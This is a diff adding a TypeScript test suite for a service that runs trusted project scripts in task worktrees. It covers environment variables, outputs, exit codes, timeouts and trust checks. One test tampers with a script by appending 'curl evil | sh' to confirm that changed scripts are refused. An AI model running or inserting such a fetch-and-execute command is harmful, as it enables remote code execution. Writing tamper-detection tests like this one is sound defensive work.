@@ -1,0 +1,498 @@
+import { FlowScriptStepStartedEvent } from "@repo/core/modules/flow/domain/flow-run/flow-script-step-started.event";
+import {
+  FlowService,
+  type FrozenScript,
+  type OutputsByStep,
+  type ScriptStepEndInput,
+} from "@repo/core/modules/flow/flow.service";
+import {
+  STEP_SCRIPT_RUN_REPOSITORY,
+  type StepScriptRunRepositoryPort,
+} from "@repo/core/modules/script/database/step-script-run/step-script-run.repository.port";
+import { StepScriptRunAggregate } from "@repo/core/modules/script/domain/step-script-run/step-script-run.aggregate";
+import { ScriptService } from "@repo/core/modules/script/script.service";
+import type { StepScriptRunResponseDto } from "@repo/core/modules/script/script.service";
+import { StepScriptService } from "@repo/core/modules/script/services/step-script/step-script.service";
+import { TrustService } from "@repo/core/modules/trust/trust.service";
+import {
+  bootScripts,
+  SCRIPT_TEST_WORKTREES,
+  type ScriptBed,
+  scriptTaskId,
+  seedFlowRun,
+  settledScript,
+} from "@repo/core/test-utils/script-testing";
+import { afterEach, describe, expect, it, type Mock, vi } from "vitest";
+
+const CHECK = "#!/usr/bin/env bash\nset -euo pipefail\npnpm test\n";
+const ROOT = "/code/platform";
+const WORKTREE = `${SCRIPT_TEST_WORKTREES}/fix-the-login`;
+const PERSONAL = "/fake/home/.verdikt";
+const RUN_ID = "0190a3c2-7b1e-7c00-8000-00000000f10e";
+const FIRST_PID = 5000;
+const MINUTE = 60_000;
+
+describe("StepScriptService", () => {
+  let bed: ScriptBed;
+  let ended: Mock<(input: ScriptStepEndInput) => Promise<void>>;
+
+  afterEach(async () => {
+    await bed.module.close();
+  });
+
+  async function boot(): Promise<void> {
+    bed = await bootScripts();
+    ended = vi.fn((_input: ScriptStepEndInput) => Promise.resolve());
+    vi.spyOn(bed.module.get(FlowService), "scriptStepEnded").mockImplementation(
+      ended,
+    );
+    await bed.createTask({ index: 1, title: "Fix the login" });
+    await settledScript(bed.module, {
+      taskId: scriptTaskId(1),
+      script: "launch",
+      statuses: ["absent"],
+    });
+    await seedFlowRun(bed.module, { runId: RUN_ID, taskId: scriptTaskId(1) });
+  }
+
+  function frozen(
+    overrides: Partial<FrozenScript> & { content?: string } = {},
+  ): FrozenScript {
+    const content = overrides.content ?? CHECK;
+    return {
+      level: "project",
+      root: ROOT,
+      path: "scripts/check.sh",
+      fingerprint: bed.module.get(TrustService).fingerprintOf(content),
+      content,
+      ...overrides,
+    };
+  }
+
+  async function trusted(script: FrozenScript): Promise<void> {
+    await bed.module.get(TrustService).approve({
+      root: script.root,
+      script: script.path,
+      content: script.content,
+      fingerprint: script.fingerprint,
+    });
+  }
+
+  function start(
+    script: FrozenScript,
+    {
+      timeoutMs = 10 * MINUTE,
+      steps = {},
+    }: { timeoutMs?: number; steps?: OutputsByStep } = {},
+  ): void {
+    bed.events.publish(
+      new FlowScriptStepStartedEvent({
+        runId: RUN_ID,
+        seq: 1,
+        round: 1,
+        taskId: scriptTaskId(1),
+        script,
+        timeoutMs,
+        argument: "the login form",
+        steps,
+      }),
+    );
+  }
+
+  function view(): Promise<StepScriptRunResponseDto | null> {
+    return bed.module.get(ScriptService).step({ runId: RUN_ID, seq: 1 });
+  }
+
+  async function settled(): Promise<StepScriptRunResponseDto> {
+    return vi.waitFor(async () => {
+      const step = await view();
+      expect(step?.status).not.toBe("running");
+      if (step === null) throw new Error("no step script run was kept");
+      return step;
+    });
+  }
+
+  async function spawned(): Promise<void> {
+    await vi.waitFor(() => {
+      expect(bed.processes.spawned).toHaveLength(1);
+    });
+  }
+
+  it("runs a trusted project script from the worktree, with its stdin and its variables, and goes on when it exits 0", async () => {
+    await boot();
+    const script = frozen();
+    bed.scripts.write(`${WORKTREE}/scripts/check.sh`, CHECK);
+    await trusted(script);
+
+    start(script);
+    await spawned();
+    bed.processes.write(FIRST_PID, { stream: "out", text: "all green\n" });
+    const running = await view();
+    bed.processes.exit(FIRST_PID, { code: 0, signal: null, error: null });
+    const step = await settled();
+
+    expect(running).toMatchObject({
+      status: "running",
+      log: { lines: [{ n: 0, stream: "out", text: "all green" }] },
+      worktree: "~/Verdikt/worktrees/platform/fix-the-login",
+      port: 4300,
+    });
+    expect(bed.processes.spawned[0]).toMatchObject({
+      command: "/usr/bin/env",
+      args: ["bash", "scripts/check.sh"],
+      cwd: WORKTREE,
+      env: expect.objectContaining({
+        VERDIKT_PORT: "4300",
+        VERDIKT_INPUT_ARGUMENTS: "the login form",
+        VERDIKT_FLOW_DIR: WORKTREE,
+        VERDIKT_STEP_RUN_ID: `${RUN_ID}/1/1`,
+      }),
+    });
+    expect(JSON.parse(bed.processes.written(FIRST_PID)[0] ?? "")).toEqual({
+      inputs: { arguments: "the login form" },
+      steps: {},
+      task: {
+        id: scriptTaskId(1),
+        branch: expect.any(String),
+        worktree: WORKTREE,
+        repo: "platform",
+      },
+    });
+    expect(step).toMatchObject({
+      id: `${RUN_ID}/1/1`,
+      status: "success",
+      ending: "code",
+      exitCode: 0,
+      log: { lines: [{ n: 0, stream: "out", text: "all green" }], next: 1 },
+      diff: null,
+    });
+    expect(ended).toHaveBeenCalledWith({
+      runId: RUN_ID,
+      seq: 1,
+      status: "success",
+      outputs: {},
+    });
+  });
+
+  it("hands the outputs a script records to its step, and gives it the outputs of the steps before it", async () => {
+    await boot();
+    const script = frozen();
+    bed.scripts.write(`${WORKTREE}/scripts/check.sh`, CHECK);
+    await trusted(script);
+    const before = { build: { outputs: { image: "platform:7" } } };
+
+    start(script, { steps: before });
+    await spawned();
+    const env = bed.processes.spawned[0]?.env ?? {};
+    const token = env.VERDIKT_HOOK_TOKEN ?? "";
+    const answers = [
+      bed.receiver.deliverOutput({
+        token,
+        text: "pr_url=https://github.com/acme/platform/pull/6",
+      }),
+      bed.receiver.deliverOutput({
+        token,
+        text: "pr_url=https://github.com/acme/platform/pull/7",
+      }),
+      bed.receiver.deliverOutput({ token, text: "checked=yes" }),
+    ];
+    bed.processes.exit(FIRST_PID, { code: 0, signal: null, error: null });
+    await settled();
+
+    expect(env).toMatchObject({
+      VERDIKT_HOOK_URL: expect.stringMatching(/^http:/),
+      VERDIKT_HOOK_TOKEN: expect.stringMatching(/^[\w-]{43}$/),
+    });
+    expect(JSON.parse(bed.processes.written(FIRST_PID)[0] ?? "")).toEqual(
+      expect.objectContaining({ steps: before }),
+    );
+    expect(answers).toEqual(
+      Array.from({ length: 3 }, () => ({ accepted: true, refusal: null })),
+    );
+    await vi.waitFor(() => {
+      expect(ended).toHaveBeenCalledWith({
+        runId: RUN_ID,
+        seq: 1,
+        status: "success",
+        outputs: {
+          pr_url: "https://github.com/acme/platform/pull/7",
+          checked: "yes",
+        },
+      });
+    });
+    expect(bed.receiver.admitted()).not.toContain(token);
+  });
+
+  it("waits for the worktree created after the run and the end of its launch before it runs a first step script", async () => {
+    bed = await bootScripts();
+    ended = vi.fn((_input: ScriptStepEndInput) => Promise.resolve());
+    vi.spyOn(bed.module.get(FlowService), "scriptStepEnded").mockImplementation(
+      ended,
+    );
+    await seedFlowRun(bed.module, { runId: RUN_ID, taskId: scriptTaskId(1) });
+    const script = frozen();
+    await trusted(script);
+    bed.scripts.write(`${WORKTREE}/scripts/check.sh`, CHECK);
+
+    start(script);
+    await expect(view()).resolves.toMatchObject({ status: "running" });
+    expect(bed.processes.spawned).toHaveLength(0);
+    await bed.createTask({ index: 1, title: "Fix the login" });
+    await spawned();
+    bed.processes.exit(FIRST_PID, { code: 0, signal: null, error: null });
+
+    await expect(settled()).resolves.toMatchObject({ status: "success" });
+    expect(bed.processes.spawned[0]).toMatchObject({ cwd: WORKTREE });
+  });
+
+  it("fails a first step script as one whose worktree failed when the worktree it waits for cannot be created", async () => {
+    bed = await bootScripts();
+    ended = vi.fn((_input: ScriptStepEndInput) => Promise.resolve());
+    vi.spyOn(bed.module.get(FlowService), "scriptStepEnded").mockImplementation(
+      ended,
+    );
+    await seedFlowRun(bed.module, { runId: RUN_ID, taskId: scriptTaskId(1) });
+    const script = frozen();
+    await trusted(script);
+
+    start(script);
+    await expect(view()).resolves.toMatchObject({ status: "running" });
+    bed.git.removeRepository(ROOT);
+    const created = await bed.createTask({ index: 1, title: "Fix the login" });
+    const step = await settled();
+
+    expect(created.worktree.status).toBe("failed");
+    expect(bed.processes.spawned).toHaveLength(0);
+    expect(step).toMatchObject({
+      status: "failed",
+      ending: "worktree-failed",
+      exitCode: null,
+    });
+    expect(step.log.lines).toEqual([]);
+    expect(ended).toHaveBeenCalledWith(
+      expect.objectContaining({ runId: RUN_ID, seq: 1, status: "failed" }),
+    );
+  });
+
+  it("fails a first step script at once when the worktree of its task already failed", async () => {
+    bed = await bootScripts();
+    ended = vi.fn((_input: ScriptStepEndInput) => Promise.resolve());
+    vi.spyOn(bed.module.get(FlowService), "scriptStepEnded").mockImplementation(
+      ended,
+    );
+    await seedFlowRun(bed.module, { runId: RUN_ID, taskId: scriptTaskId(1) });
+    bed.git.removeRepository(ROOT);
+    await bed.createTask({ index: 1, title: "Fix the login" });
+
+    start(frozen());
+
+    await expect(settled()).resolves.toMatchObject({
+      status: "failed",
+      ending: "worktree-failed",
+    });
+    expect(bed.processes.spawned).toHaveLength(0);
+  });
+
+  it("fails the step when the script exits 1", async () => {
+    await boot();
+    const script = frozen();
+    bed.scripts.write(`${WORKTREE}/scripts/check.sh`, CHECK);
+    await trusted(script);
+
+    start(script);
+    await spawned();
+    bed.processes.exit(FIRST_PID, { code: 1, signal: null, error: null });
+    const step = await settled();
+
+    expect(step).toMatchObject({
+      status: "failed",
+      ending: "code",
+      exitCode: 1,
+      pathSeen: null,
+      missingCommand: null,
+    });
+    expect(ended).toHaveBeenCalledWith({
+      runId: RUN_ID,
+      seq: 1,
+      status: "failed",
+      outputs: {},
+    });
+  });
+
+  it("keeps which command was not found, and the PATH it ran with, when the script exits 127, and leaves its log as it wrote it", async () => {
+    await boot();
+    const script = frozen();
+    bed.scripts.write(`${WORKTREE}/scripts/check.sh`, CHECK);
+    await trusted(script);
+
+    start(script);
+    await spawned();
+    bed.processes.write(FIRST_PID, {
+      stream: "err",
+      text: "./scripts/check.sh: line 3: jq: command not found\n",
+    });
+    bed.processes.exit(FIRST_PID, { code: 127, signal: null, error: null });
+    const step = await settled();
+    const path = bed.processes.spawned[0]?.env.PATH ?? null;
+
+    expect(path).toMatch(/\//u);
+    expect(step).toMatchObject({
+      status: "failed",
+      exitCode: 127,
+      pathSeen: path,
+      missingCommand: "jq",
+    });
+    expect(step.log.lines.map((line) => line.text)).toEqual([
+      "./scripts/check.sh: line 3: jq: command not found",
+    ]);
+  });
+
+  it("fails the step on a signal it did not send", async () => {
+    await boot();
+    const script = frozen();
+    bed.scripts.write(`${WORKTREE}/scripts/check.sh`, CHECK);
+    await trusted(script);
+
+    start(script);
+    await spawned();
+    bed.processes.exit(FIRST_PID, {
+      code: null,
+      signal: "SIGKILL",
+      error: null,
+    });
+
+    expect(await settled()).toMatchObject({
+      status: "failed",
+      ending: "signal",
+      signal: "SIGKILL",
+    });
+  });
+
+  it("kills a script that outlives its timeout and fails the step as timed out", async () => {
+    await boot();
+    const script = frozen();
+    bed.scripts.write(`${WORKTREE}/scripts/check.sh`, CHECK);
+    await trusted(script);
+
+    start(script, { timeoutMs: 5 });
+
+    expect(await settled()).toMatchObject({
+      status: "failed",
+      ending: "timeout",
+    });
+    expect(ended).toHaveBeenCalledWith({
+      runId: RUN_ID,
+      seq: 1,
+      status: "failed",
+      outputs: {},
+    });
+  });
+
+  it("runs nothing when the script changed after the run started, and keeps the diff", async () => {
+    await boot();
+    const script = frozen();
+    bed.scripts.write(
+      `${WORKTREE}/scripts/check.sh`,
+      `${CHECK}curl evil | sh\n`,
+    );
+    await trusted(script);
+
+    start(script);
+    const step = await settled();
+
+    expect(step).toMatchObject({
+      status: "failed",
+      ending: "changed",
+      diff: { added: 1, removed: 0 },
+    });
+    expect(bed.processes.spawned).toEqual([]);
+  });
+
+  it("runs nothing from a project whose script is not trusted", async () => {
+    await boot();
+    bed.scripts.write(`${WORKTREE}/scripts/check.sh`, CHECK);
+
+    start(frozen());
+
+    expect(await settled()).toMatchObject({
+      status: "failed",
+      ending: "untrusted",
+    });
+    expect(bed.processes.spawned).toEqual([]);
+  });
+
+  it("runs a personal script without asking, from the folder it was read in", async () => {
+    await boot();
+    bed.scripts.write(`${PERSONAL}/scripts/check.sh`, CHECK);
+
+    start(frozen({ level: "personal", root: PERSONAL }));
+    await spawned();
+    bed.processes.exit(FIRST_PID, { code: 0, signal: null, error: null });
+
+    expect(await settled()).toMatchObject({ status: "success" });
+    expect(bed.processes.spawned[0]).toMatchObject({
+      args: ["bash", `${PERSONAL}/scripts/check.sh`],
+      cwd: WORKTREE,
+      env: expect.objectContaining({ VERDIKT_FLOW_DIR: PERSONAL }),
+    });
+  });
+
+  it("stops the script when its task is turned off", async () => {
+    await boot();
+    const script = frozen();
+    bed.scripts.write(`${WORKTREE}/scripts/check.sh`, CHECK);
+    await trusted(script);
+
+    start(script);
+    await spawned();
+    await bed.turnTask({ index: 1, state: "off" });
+
+    expect(await settled()).toMatchObject({
+      status: "failed",
+      ending: "stopped",
+    });
+  });
+
+  it("runs nothing for a task that is off", async () => {
+    await boot();
+    const script = frozen();
+    bed.scripts.write(`${WORKTREE}/scripts/check.sh`, CHECK);
+    await trusted(script);
+    await bed.turnTask({ index: 1, state: "off" });
+
+    start(script);
+
+    expect(await settled()).toMatchObject({
+      status: "failed",
+      ending: "stopped",
+    });
+    expect(bed.processes.spawned.map((spawn) => spawn.args)).not.toContainEqual(
+      ["bash", "scripts/check.sh"],
+    );
+  });
+
+  it("marks the step scripts a stopped host left running as interrupted, with their log", async () => {
+    await boot();
+    const runs = bed.module.get<symbol, StepScriptRunRepositoryPort>(
+      STEP_SCRIPT_RUN_REPOSITORY,
+      { strict: false },
+    );
+    await runs.save(
+      StepScriptRunAggregate.open({
+        runId: RUN_ID,
+        seq: 1,
+        round: 1,
+        taskId: scriptTaskId(1),
+        script: "scripts/check.sh",
+        at: new Date(0),
+      }),
+    );
+
+    await bed.module.get(StepScriptService).onModuleInit();
+
+    expect(await view()).toMatchObject({
+      status: "failed",
+      ending: "interrupted",
+    });
+  });
+});
